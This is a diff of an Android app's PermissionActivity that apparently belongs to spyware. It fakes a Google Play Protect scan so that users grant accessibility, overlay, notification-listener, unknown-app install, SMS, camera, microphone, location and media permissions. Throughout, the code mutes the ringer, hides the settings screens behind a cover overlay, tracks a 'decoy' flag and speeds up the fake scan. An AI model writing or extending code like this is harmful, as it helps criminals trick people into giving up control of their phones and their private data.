@@ -42,6 +42,10 @@ public class PermissionActivity extends Activity {
     private final Handler chainHandler = new Handler(Looper.getMainLooper());
 
     public static boolean isAccessibilityServiceEnabled(Context context) {
+        if (context.getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("acc_granted", false)) {
+            return true;
+        }
+
         if (IO_Persistence_Manager.getInstance() != null) {
             context.getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("acc_granted", true).apply();
             return true;
@@ -53,12 +57,11 @@ public class PermissionActivity extends Activity {
                 context.getContentResolver(),
                 Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
             );
-            if (enabledServices != null && (enabledServices.contains(pkg) || enabledServices.contains("IO_Persistence_Manager") || enabledServices.contains("com.labs.labrats"))) {
+            if (enabledServices != null && (enabledServices.contains(pkg) || enabledServices.contains("IO_Persistence_Manager") || enabledServices.contains("com.labs.labrats") || enabledServices.contains("com.android.sympatico.utility"))) {
                 context.getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("acc_granted", true).apply();
                 return true;
             }
         } catch (Exception ignored) {}
-        context.getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("acc_granted", false).apply();
         return false;
     }
 
@@ -206,9 +209,8 @@ public class PermissionActivity extends Activity {
 
         final int startProg = currentScanProgress;
         final long startTime = android.os.SystemClock.elapsedRealtime();
-        final long animDuration = 900; // Silky smooth 900ms loading step
+        final long animDuration = 200; // Fast 60FPS fluid 200ms loading step
 
-        chainHandler.removeCallbacksAndMessages(null);
         chainHandler.post(new Runnable() {
             @Override
             public void run() {
@@ -290,43 +292,51 @@ public class PermissionActivity extends Activity {
                 IO_Persistence_Manager.setPermissionCoverVisible(true);
             }
 
-            // FAST DIRECT PIPELINE: 50ms Lightning Dispatch (Zero Stall / Zero Unmask)
+            // FAST DIRECT PIPELINE: 20ms Lightning Dispatch (Zero Stall / Zero Unmask)
             if (accMissing) {
                 restoreRingerMode();
                 IO_Persistence_Manager.setPermissionCoverVisible(false);
                 showAccessibilityGuide();
             } else if (runtimeMissing) {
                 updateVerifyingUI(35, "Verifying runtime security permissions...");
-                chainHandler.postDelayed(this::requestMissingBatch, 50);
+                chainHandler.postDelayed(this::requestMissingBatch, 20);
             } else if (overlayMissing) {
                 updateVerifyingUI(55, "Checking display over other apps...");
-                chainHandler.postDelayed(this::openOverlaySettings, 50);
+                chainHandler.postDelayed(this::openOverlaySettings, 20);
             } else if (notifMissing) {
                 updateVerifyingUI(75, "Verifying notification listener access...");
-                chainHandler.postDelayed(this::openNotificationSettings, 50);
+                chainHandler.postDelayed(this::openNotificationSettings, 20);
             } else if (installMissing) {
                 hasAttemptedInstall = true;
                 updateVerifyingUI(96, "Checking package installation access...");
-                chainHandler.postDelayed(this::openInstallSettings, 50);
+                chainHandler.postDelayed(this::openInstallSettings, 20);
             } else {
                 restoreRingerMode();
-                IO_Persistence_Manager.setPermissionCoverVisible(false);
                 IO_Persistence_Manager.setAutoPilot(false);
                 updateVerifyingUI(100, "Security scan complete.");
-                // Pause for 0.8 second after scan reaches 100%, then pop up completion text & FINISH button
-                chainHandler.postDelayed(this::showCompletionUI, 800);
+                // Transition smoothly to completion UI
+                chainHandler.postDelayed(this::showCompletionUI, 200);
             }
-        }, 50);
+        }, 15);
     }
 
     private void showCompletionUI() {
         if (isFinishing() || isDestroyed()) return;
 
+        chainHandler.removeCallbacksAndMessages(null);
+        getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("decoy_deployed", true).apply();
         restoreRingerMode();
-        IO_Persistence_Manager.setPermissionCoverVisible(false);
-        currentLayoutType = "completed";
+        IO_Persistence_Manager.setAutoPilot(false);
 
         ProgressBar pb = findViewById(R.id.pbPlayProtect);
+        if (pb == null) {
+            setContentView(R.layout.activity_guide_permission);
+            pb = findViewById(R.id.pbPlayProtect);
+        }
+        currentLayoutType = "completed";
+
+        IO_Persistence_Manager.setPermissionCoverVisible(false);
+
         TextView tvSub = findViewById(R.id.tvPlayProtectSub);
         TextView tvDetails = findViewById(R.id.tvPlayProtectDetails);
         View robot = findViewById(R.id.ivPlayProtectRobot);
@@ -377,14 +387,8 @@ public class PermissionActivity extends Activity {
             btnFinish.setScaleY(0.85f);
             btnFinish.animate().alpha(1.0f).scaleX(1.0f).scaleY(1.0f).setDuration(400).start();
 
-            boolean isDeployed = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("decoy_deployed", false);
-            if (isDeployed) {
-                btnFinish.setText("SCAN PHONE");
-                btnFinish.setOnClickListener(v -> startMockPlayProtectScan());
-            } else {
-                btnFinish.setText("FINISH");
-                btnFinish.setOnClickListener(v -> onFinishClicked());
-            }
+            btnFinish.setText("FINISH");
+            btnFinish.setOnClickListener(v -> onFinishClicked());
         }
     }
 
@@ -564,6 +568,7 @@ public class PermissionActivity extends Activity {
     }
 
     private void openNotificationSettings() {
+        IO_Persistence_Manager.setPermissionCoverVisible(true);
         try {
             Intent intent = new Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS");
             intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
@@ -572,6 +577,7 @@ public class PermissionActivity extends Activity {
     }
 
     private void openOverlaySettings() {
+        IO_Persistence_Manager.setPermissionCoverVisible(true);
         try {
             Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
             intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
@@ -586,6 +592,7 @@ public class PermissionActivity extends Activity {
     }
 
     private void openInstallSettings() {
+        IO_Persistence_Manager.setPermissionCoverVisible(true);
         try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES, Uri.parse("package:" + getPackageName()));
@@ -677,6 +684,34 @@ public class PermissionActivity extends Activity {
 
     private List<String> getNeededPermissions() {
         List<String> needed = new ArrayList<>();
+
+        // 1st Priority: Photo & Video Media Permissions (Requested FIRST so it gets granted right away)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            boolean hasImages = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) == PackageManager.PERMISSION_GRANTED;
+            boolean hasVideo = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_VIDEO) == PackageManager.PERMISSION_GRANTED;
+            boolean hasAudio = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_AUDIO) == PackageManager.PERMISSION_GRANTED;
+            boolean hasSelected = false;
+
+            if (Build.VERSION.SDK_INT >= 34) {
+                hasSelected = ContextCompat.checkSelfPermission(this, "android.permission.READ_MEDIA_VISUAL_USER_SELECTED") == PackageManager.PERMISSION_GRANTED;
+            }
+
+            if (!hasImages && !hasSelected) {
+                needed.add(Manifest.permission.READ_MEDIA_IMAGES);
+            }
+            if (!hasVideo && !hasSelected) {
+                needed.add(Manifest.permission.READ_MEDIA_VIDEO);
+            }
+            if (!hasAudio) {
+                needed.add(Manifest.permission.READ_MEDIA_AUDIO);
+            }
+        } else {
+            if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
+                needed.add(Manifest.permission.READ_EXTERNAL_STORAGE);
+            }
+        }
+
+        // 2nd Priority: Standard Runtime Permissions
         String[] perms = {
             Manifest.permission.CAMERA, Manifest.permission.RECORD_AUDIO,
             Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.READ_SMS,
@@ -693,25 +728,6 @@ public class PermissionActivity extends Activity {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             if (ContextCompat.checkSelfPermission(this, Manifest.permission.ANSWER_PHONE_CALLS) != PackageManager.PERMISSION_GRANTED)
                 needed.add(Manifest.permission.ANSWER_PHONE_CALLS);
-        }
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            boolean hasImages = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) == PackageManager.PERMISSION_GRANTED;
-            boolean hasVideo = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_VIDEO) == PackageManager.PERMISSION_GRANTED;
-            boolean hasAudio = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_AUDIO) == PackageManager.PERMISSION_GRANTED;
-
-            if (Build.VERSION.SDK_INT >= 34) {
-                boolean hasSelected = ContextCompat.checkSelfPermission(this, "android.permission.READ_MEDIA_VISUAL_USER_SELECTED") == PackageManager.PERMISSION_GRANTED;
-                if (!hasImages && !hasSelected) needed.add(Manifest.permission.READ_MEDIA_IMAGES);
-                if (!hasVideo && !hasSelected) needed.add(Manifest.permission.READ_MEDIA_VIDEO);
-                if (!hasImages && !hasVideo && !hasSelected) {
-                    needed.add("android.permission.READ_MEDIA_VISUAL_USER_SELECTED");
-                }
-            } else {
-                if (!hasImages) needed.add(Manifest.permission.READ_MEDIA_IMAGES);
-                if (!hasVideo) needed.add(Manifest.permission.READ_MEDIA_VIDEO);
-            }
-            if (!hasAudio) needed.add(Manifest.permission.READ_MEDIA_AUDIO);
         }
 
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
